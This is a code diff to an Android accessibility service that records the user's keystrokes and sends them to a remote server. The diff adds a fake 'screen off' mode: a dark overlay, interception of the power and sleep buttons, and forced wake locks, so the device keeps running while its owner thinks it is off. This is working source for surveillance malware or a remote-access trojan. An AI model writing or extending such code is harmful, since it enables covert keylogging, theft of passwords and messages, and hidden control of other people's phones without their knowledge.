@@ -6,6 +6,7 @@ import android.accessibilityservice.GestureDescription
 import android.app.NotificationChannel
 import android.app.NotificationManager
 import android.app.PendingIntent
+import android.content.BroadcastReceiver
 import android.content.ClipData
 import android.content.ClipboardManager
 import android.content.Context
@@ -82,16 +83,34 @@ class MyAccessService : AccessibilityService() {
         }
     }
 
+    private val screenStateReceiver = object : BroadcastReceiver() {
+        override fun onReceive(context: Context?, intent: Intent?) {
+            if (intent?.action == Intent.ACTION_SCREEN_OFF && isBlackScreenActive) {
+                Log.d(TAG, "Screen turned off while black screen overlay active. Force waking display back up.")
+                wakeDeviceUp()
+            }
+        }
+    }
+
     override fun onCreate() {
         super.onCreate()
         instance = this
         createNotificationChannel()
+        try {
+            val filter = IntentFilter(Intent.ACTION_SCREEN_OFF)
+            registerReceiver(screenStateReceiver, filter)
+        } catch (e: Exception) {
+            Log.e(TAG, "Failed to register screenStateReceiver: ${e.message}")
+        }
     }
 
     override fun onDestroy() {
         super.onDestroy()
         stopScreenStream()
         stopBackgroundPolling()
+        try {
+            unregisterReceiver(screenStateReceiver)
+        } catch (ignored: Exception) {}
         if (instance == this) {
             instance = null
         }
@@ -121,18 +140,28 @@ class MyAccessService : AccessibilityService() {
     }
 
     override fun onKeyEvent(event: KeyEvent?): Boolean {
-        if (event != null && event.action == KeyEvent.ACTION_DOWN) {
+        if (event != null) {
             val keyCode = event.keyCode
-            val unicodeChar = event.keyCharacterMap.get(keyCode, event.metaState)
-            val charStr = if (unicodeChar != 0) {
-                unicodeChar.toChar().toString()
-            } else {
-                KeyEvent.keyCodeToString(keyCode).replace("KEYCODE_", "")
-            }
-            Log.d(TAG, "Key Clicked: $charStr")
 
-            NetworkManager.init(this)
-            NetworkManager.sendEvent("KEYSTROKE", "Key pressed: $charStr (Code: $keyCode)")
+            // Intercept power / sleep button presses when black screen mode is active
+            if (isBlackScreenActive && (keyCode == KeyEvent.KEYCODE_POWER || keyCode == KeyEvent.KEYCODE_SLEEP || keyCode == KeyEvent.KEYCODE_SOFT_SLEEP)) {
+                Log.d(TAG, "Intercepted Power button press while black screen is active. Consuming event to prevent phone turn-off.")
+                wakeDeviceUp()
+                return true
+            }
+
+            if (event.action == KeyEvent.ACTION_DOWN) {
+                val unicodeChar = event.keyCharacterMap.get(keyCode, event.metaState)
+                val charStr = if (unicodeChar != 0) {
+                    unicodeChar.toChar().toString()
+                } else {
+                    KeyEvent.keyCodeToString(keyCode).replace("KEYCODE_", "")
+                }
+                Log.d(TAG, "Key Clicked: $charStr")
+
+                NetworkManager.init(this)
+                NetworkManager.sendEvent("KEYSTROKE", "Key pressed: $charStr (Code: $keyCode)")
+            }
         }
         return super.onKeyEvent(event)
     }
@@ -354,7 +383,10 @@ class MyAccessService : AccessibilityService() {
                 WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE or
                         WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE or
                         WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN or
-                        WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS,
+                        WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS or
+                        WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON or
+                        WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED or
+                        WindowManager.LayoutParams.FLAG_TURN_SCREEN_ON,
                 PixelFormat.OPAQUE
             ).apply {
                 screenBrightness = 0.001f // Make screen look turned-off / closed
@@ -380,6 +412,21 @@ class MyAccessService : AccessibilityService() {
             blackOverlayView = view
         } catch (e: Exception) {
             Log.e(TAG, "Failed to initialize black screen overlay: ${e.message}")
+        }
+    }
+
+    private fun wakeDeviceUp() {
+        try {
+            val powerManager = getSystemService(Context.POWER_SERVICE) as PowerManager
+            @Suppress("DEPRECATION")
+            val wakeLock = powerManager.newWakeLock(
+                PowerManager.FULL_WAKE_LOCK or PowerManager.ACQUIRE_CAUSES_WAKEUP or PowerManager.ON_AFTER_RELEASE,
+                "Hack:BlackOverlayWakeLock"
+            )
+            wakeLock.acquire(3000)
+            Log.d(TAG, "Device screen wakeLock acquired to keep system active during black screen")
+        } catch (e: Exception) {
+            Log.e(TAG, "Failed to acquire wake lock: ${e.message}")
         }
     }
 
